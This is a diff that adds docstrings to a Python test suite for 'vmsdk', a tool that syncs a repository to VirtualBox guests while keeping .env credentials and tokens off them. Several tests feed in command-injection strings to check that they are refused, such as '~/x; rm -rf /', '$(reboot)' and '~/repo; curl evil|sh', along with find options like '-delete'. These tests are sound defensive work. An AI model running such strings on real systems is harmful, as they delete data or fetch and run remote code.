@@ -148,6 +148,15 @@ class TestConstruction(unittest.TestCase):
         self.assertEqual(vm.password, "pw")
 
     def test_literal_user_wins_over_stale_env_var(self):
+        """A registry entry's literal 'user' must win over
+        'user_env', even when the env var it names is set to something else
+        entirely — this is the exact failure mode that shipped silently
+        (ubuntu_new's real guest user is 'himmel'; .env's ubuntu_vm_user was
+        stale at the retired VM's 'osboxes', and vmsdk failed BOTH password
+        and key auth because it connected as the wrong user for both
+        attempts, not because the lane was down). Uses a throwaway registry
+        + a POISONED env var so this is provable without touching the real
+        scripts/lib/vms.json or scripts/lib/.env."""
         import tempfile
         tmp = tempfile.mkdtemp()
         self.addCleanup(lambda: shutil.rmtree(tmp, ignore_errors=True))
@@ -167,6 +176,8 @@ class TestConstruction(unittest.TestCase):
         self.assertEqual(vm.user, "himmel")
 
     def test_no_literal_user_falls_back_to_user_env(self):
+        """Back-compat: an entry with no literal 'user' key still resolves
+        from user_env exactly as before this fix."""
         import tempfile
         tmp = tempfile.mkdtemp()
         self.addCleanup(lambda: shutil.rmtree(tmp, ignore_errors=True))
@@ -1402,6 +1413,7 @@ class TestSyncRepo(unittest.TestCase):
         self.assertIn("--exclude=.claude/worktrees", joined)
 
     def test_command_excludes_dotenv_secrets(self):
+        """`.env` (VM creds + GitHub PAT) must never be tar'd to the guest."""
         vm = self._vm()
         argv = self._captured_argv(vm, r"C:\Users\x\himmel")
         joined = " ".join(str(a) for a in argv)
@@ -1409,6 +1421,7 @@ class TestSyncRepo(unittest.TestCase):
         self.assertIn("--exclude=.env.*", joined)
 
     def test_no_backslashes_in_command_for_windows_path(self):
+        """Forward-slash conversion must cover both key and local_root."""
         vm = self._vm()
         argv = self._captured_argv(vm, r"C:\Users\x\himmel")
         pipe_str = str(argv[-1])
@@ -1481,6 +1494,8 @@ class TestKnownHostsReset(unittest.TestCase):
         self.assertIn("StrictHostKeyChecking=accept-new", pipe)
 
     def test_spaced_home_keeps_known_hosts_and_key_as_one_path_each(self):
+        """ssh splits a UserKnownHostsFile value on spaces and the pipe shell
+        splits -i: a HOME with a space must still name one file each."""
         spaced = Path(self.home) / "a b"
         spaced.mkdir()
         with mock.patch.dict(os.environ, {"HOME": str(spaced)}):
@@ -1509,6 +1524,8 @@ class TestKnownHostsReset(unittest.TestCase):
                          b"[127.0.0.1]:2222 ssh-ed25519 AAAAstation\n")
 
     def test_changed_host_key_after_restore_leaves_nothing_to_mismatch(self):
+        """The file the sync_repo options name holds no key after a restore, so
+        the regenerated host key is learned (accept-new) instead of rejected."""
         vm = self._vm()
         self.kh_dir.mkdir(parents=True)
         named = self.kh_dir / "ubuntu_new"
@@ -1578,11 +1595,15 @@ class TestSecretBoundary(unittest.TestCase):
             self.assertIn("--exclude=" + g, pipe)
 
     def test_secret_globs_are_shell_quoted(self):
+        """An unquoted --exclude=*.local.json can be glob-expanded by the pipe's
+        bash before tar sees it, silently dropping the exclusion."""
         pipe = self._sync_pipe(self._vm())
         self.assertIn("'--exclude=*.local.json'", pipe)
         self.assertIn("'--exclude=.env.*'", pipe)
 
     def test_sync_repo_refuses_when_guest_scan_finds_a_secret(self):
+        """RED control: a caller-supplied exclude list that omits the secrets
+        (the pre-fix shape) leaves a .env on the guest; sync_repo must refuse."""
         vm = self._vm()
         with mock.patch.object(vmsdk.subprocess, "run",
                                return_value=mock.Mock(returncode=0, stderr="")), \
@@ -1593,6 +1614,8 @@ class TestSecretBoundary(unittest.TestCase):
         self.assertIn("REFUSING", str(cm.exception))
 
     def test_caller_supplied_excludes_cannot_drop_the_secret_set(self):
+        """A custom excludes tuple used to REPLACE the defaults, so the secrets
+        crossed the boundary before the post-copy scan could refuse them."""
         pipe = self._sync_pipe(self._vm(), excludes=(".git",))
         import shlex
         toks = shlex.split(pipe)
@@ -1623,6 +1646,8 @@ class TestSecretBoundary(unittest.TestCase):
         return cmds, snap
 
     def test_snapshot_scans_home_and_the_staging_dirs_only(self):
+        """The tracked VM scripts stage under two fixed /tmp dirs; those plus ~
+        are the scan surface. A bare /tmp scan is NOT (unreadable siblings)."""
         cmds, snap = self._snapshot_with(present=self._STAGING)
         scans = [c for c in cmds if "; _s " in c]
         self.assertTrue(any(c.endswith("; _s ~") for c in scans), scans)
@@ -1632,6 +1657,8 @@ class TestSecretBoundary(unittest.TestCase):
         snap.assert_called_once()
 
     def test_snapshot_ignores_unreadable_tmp_siblings(self):
+        """find on all of /tmp exits non-zero on root-owned 0700 dirs, which
+        refused every clean running guest; absent staging dirs are skipped."""
         cmds, snap = self._snapshot_with(present=())
         snap.assert_called_once()
         self.assertFalse(any("; _s /tmp/" in c for c in cmds), cmds)
@@ -1643,6 +1670,10 @@ class TestSecretBoundary(unittest.TestCase):
         self.assertIn("REFUSING", str(cm.exception))
 
     def test_snapshot_scans_staging_dirs_with_the_full_profile(self):
+        """A staging dir holds a host-staged tree, so the whole secret set
+        applies there (the env profile drops *.local.json, which is right only
+        for a guest home). The fake find reports the file only when the scan
+        command actually names *.local.json."""
         d = self._STAGING[1]
         vm = self._vm()
         def fake_run(cmd, *a, **k):
@@ -1816,6 +1847,7 @@ class TestSecretBoundary(unittest.TestCase):
         s.assert_called_once_with("maint-1")
 
     def test_snapshot_of_powered_off_guest_is_refused(self):
+        """A guest that cannot be scanned is not a clean guest."""
         vm = self._vm()
         with mock.patch.object(vmsdk.vbox, "is_running", return_value=False), \
              mock.patch.object(vmsdk.vbox, "take_snapshot") as take:
@@ -1845,12 +1877,16 @@ class TestSecretBoundary(unittest.TestCase):
                     snap.assert_called_once_with("b", skip_secret_scan=False)
 
     def test_scan_root_cannot_be_a_find_option(self):
+        """A leading-hyphen root becomes a find EXPRESSION: -quit scans nothing
+        (rc 0) and -delete deletes. Both spellings must refuse it."""
         for bad in ("-quit", "-delete", "-H"):
             for prof in ("full", "env"):
                 with self.assertRaises(vmsdk.VMError):
                     vmsdk.secret_scan_cmd(bad, prof)
 
     def test_push_file_refuses_the_whole_secret_set(self):
+        """push_file guarded only a .env* basename, so a *.local.json crossed the
+        boundary through the push CLI."""
         vm = self._vm()
         for name in ("settings.local.json", "x.local.json", ".env", ".env.prod"):
             with self.assertRaises(vmsdk.VMError) as cm:
@@ -1858,6 +1894,8 @@ class TestSecretBoundary(unittest.TestCase):
             self.assertIn("refusing", str(cm.exception))
 
     def test_assert_guest_clean_wraps_a_run_exception(self):
+        """An ssh failure during the scan must surface as the VMError contract
+        (REFUSING), not a raw exception out of the CLI handlers."""
         vm = self._vm()
         with mock.patch.object(vm, "run", side_effect=OSError("ssh down")):
             with self.assertRaises(vmsdk.VMError) as cm:
@@ -1879,6 +1917,8 @@ class TestSecretBoundary(unittest.TestCase):
                     vmsdk.secret_scan_cmd(bad, prof)
 
     def test_sync_repo_refuses_an_unscannable_dest_before_any_transfer(self):
+        """A dest the post-copy scan would refuse must stop BEFORE the tar pipe
+        runs — not after every file already crossed."""
         vm = self._vm()
         with mock.patch.object(vmsdk.subprocess, "run") as run, \
              mock.patch.object(vm, "run", return_value=(0, "")):
@@ -1894,10 +1934,14 @@ class TestSecretBoundary(unittest.TestCase):
         self.assertEqual(remote, "mkdir -p ~/'my repo' && tar xzf - -C ~/'my repo'")
 
     def test_scan_follows_a_symlinked_root(self):
+        """find without -H lists only the link itself, so a root that is a
+        symlink to the checkout would scan as clean."""
         for prof in ("full", "env"):
             self.assertIn('find -H "$d" -xdev', vmsdk.secret_scan_cmd("~/x", prof))
 
     def test_scan_command_parity_with_the_bash_helper(self):
+        """vmsdk and scripts/lib/vm-guest-excludes.sh are two spellings of one
+        boundary; this pins them together so neither drifts alone."""
         import subprocess
         lib = Path(__file__).resolve().parent / "vm-guest-excludes.sh"
         for prof in ("full", "env"):
@@ -1944,6 +1988,8 @@ class TestScanCommandLocally(unittest.TestCase):
         self.assertEqual((clean.returncode, clean.stdout), (0, ""), clean.stderr)
 
     def test_shared_link_targets_are_scanned_once(self):
+        """Layers k=1..10, each with two directory links to the next: the
+        innermost layer was scanned 2^10 times."""
         lay = self.tmp / "layers"
         (lay / "L10").mkdir(parents=True)
         (lay / "L10" / ".env").touch()
@@ -2069,6 +2115,7 @@ class TestInstallPlugin(unittest.TestCase):
                 vm.install_plugin("~/github/himmel/marketplace", "obsidian-triage")
 
     def test_nonzero_install_rc_is_tolerated_if_list_confirms(self):
+        """install can exit nonzero (already-installed); verify step is authoritative."""
         vm = self._vm()
         def fake_run(cmd, **kw):
             if "cat" in cmd and "marketplace.json" in cmd:
@@ -2103,6 +2150,7 @@ class TestDriveClaude(unittest.TestCase):
         return fake_run, calls
 
     def test_happy_path_ordering_billing_quoting_abscwd(self):
+        """(a) ordering, (b) billing guard, (c) quoting, (d) absolute cwd."""
         import shlex
         vm = self._vm()
         prompt = 'she said "go" and it\'s done'
@@ -2177,6 +2225,7 @@ class TestDriveClaude(unittest.TestCase):
                 vm.drive_claude("hello", cwd="~/nonexistent")
 
     def test_trust_failure_is_non_fatal(self):
+        """Non-zero from ensure-workspace-trust.sh must not raise."""
         vm = self._vm()
         fake_run, calls = self._make_fake_run([
             ("bash -lc 'command -v claude'", (0, "/usr/local/bin/claude\n")),
@@ -2189,6 +2238,7 @@ class TestDriveClaude(unittest.TestCase):
         self.assertEqual(rc, 0)
 
     def test_returns_rc_and_out_from_drive(self):
+        """rc=124 (guest timeout kill) is passed through, not raised."""
         vm = self._vm()
         fake_run, _ = self._make_fake_run([
             ("bash -lc 'command -v claude'", (0, "/usr/local/bin/claude\n")),
@@ -2259,6 +2309,8 @@ class TestPushFile(unittest.TestCase):
         self.assertEqual(rename_dst, "/home/u/handover-inbox/h.md")
 
     def test_upload_failure_raises_vmerror_and_still_closes_sftp(self):
+        """A mid-putfo failure (e.g. a dropped connection) must surface as a
+        clean VMError, and the sftp handle must still be closed (finally)."""
         vm = self._vm()
         sftp = self._FakeSFTP(putfo_exc=OSError("connection reset"))
         def fake_run(cmd, **kw):
@@ -2270,6 +2322,9 @@ class TestPushFile(unittest.TestCase):
         self.assertTrue(sftp.closed)
 
     def test_skip_if_exists_skips_upload_when_final_path_present(self):
+        """Same-digest retry (skip_if_exists=True): the final path already
+        exists on the guest -> no upload/rename happens at all, removing the
+        rewrite window on a file an already-armed job may be reading."""
         vm = self._vm()
         sftp = self._FakeSFTP()
         run_calls = []
@@ -2308,6 +2363,7 @@ class TestPushFile(unittest.TestCase):
             vm.push_file(str(Path(self.tmp) / "absent.md"), "~/x/absent.md")
 
     def test_env_basename_refused(self):
+        """VM creds + PAT live in .env — it must never be pushed to the guest."""
         vm = self._vm()
         envfile = Path(self.tmp) / ".env"
         envfile.write_text("secret=1\n")
@@ -2322,6 +2378,8 @@ class TestPushFile(unittest.TestCase):
                 vm.push_file(str(self.local), "~/x/h.md")
 
     def test_shell_metacharacters_in_remote_refused(self):
+        """remote is interpolated unquoted (guest ~ expansion) — charset-
+        validate so a crafted destination cannot inject guest commands."""
         vm = self._vm()
         for evil in ("~/x; rm -rf /", "~/x/$(reboot)", "~/x/`id`", "~/x/a b"):
             with mock.patch.object(vm, "run") as r:
@@ -2367,6 +2425,8 @@ class TestTriggerClaude(unittest.TestCase):
                          "~/Documents/github/himmel")  # leak-allow: hostname assertion on the default drive-claude working dir
 
     def test_same_basename_different_sources_distinct_guest_paths(self):
+        """codex-adv CR: next-session-N.md exists in many buckets — two
+        different host handovers must never map to the same inbox path."""
         vm = self._vm()
         other_dir = Path(self.tmp) / "other-bucket"
         other_dir.mkdir()
@@ -2386,6 +2446,9 @@ class TestTriggerClaude(unittest.TestCase):
             self.assertTrue(r.endswith(f"-{self.local.name}"))
 
     def test_edited_content_never_mutates_earlier_delivery(self):
+        """codex-adv CR round 2: a retry with EDITED content must target a NEW
+        guest path. Same content retries hit the same path (idempotent,
+        byte-identical)."""
         vm = self._vm()
         remotes = []
         def fake_push(local, remote, **kw):
@@ -2410,6 +2473,10 @@ class TestTriggerClaude(unittest.TestCase):
         self.assertEqual(dc.call_args.kwargs.get("cwd"), "~/himmel")
 
     def test_missing_handover_raises_vmerror_not_raw_exception(self):
+        """Path(...).resolve() does not require
+        existence — the hoisted is_file() check must raise a clean VMError
+        before the digest read, not a raw FileNotFoundError, and push_file
+        must never be reached."""
         vm = self._vm()
         missing = str(Path(self.tmp) / "absent.md")
         with mock.patch.object(vm, "push_file") as pf:
@@ -2419,6 +2486,8 @@ class TestTriggerClaude(unittest.TestCase):
         self.assertIn("not found", str(cm.exception))
 
     def test_shell_metacharacters_in_cwd_refused(self):
+        """cwd is interpolated unquoted into guest cd commands — charset-
+        validate so a crafted cwd cannot inject guest commands."""
         vm = self._vm()
         for evil in ("~/repo; curl evil|sh", "$(id)", "~/a b"):
             with mock.patch.object(vm, "push_file") as pf, \
@@ -2444,6 +2513,8 @@ class TestTriggerCLI(unittest.TestCase):
         t.assert_called_once_with("h.md", cwd="~/himmel", timeout=60)
 
     def test_trigger_timed_flag_exit_2(self):
+        """--at went with the guest's timed resume: a usage error, never a
+        silent immediate run."""
         with self._env(), mock.patch.object(vmsdk, "_load_dotenv_into_env"), \
              mock.patch.object(vmsdk.VM, "trigger_claude") as t:
             rc = vmsdk.main(["ubuntu_new", "trigger", "h.md", "--at", "22:30"])
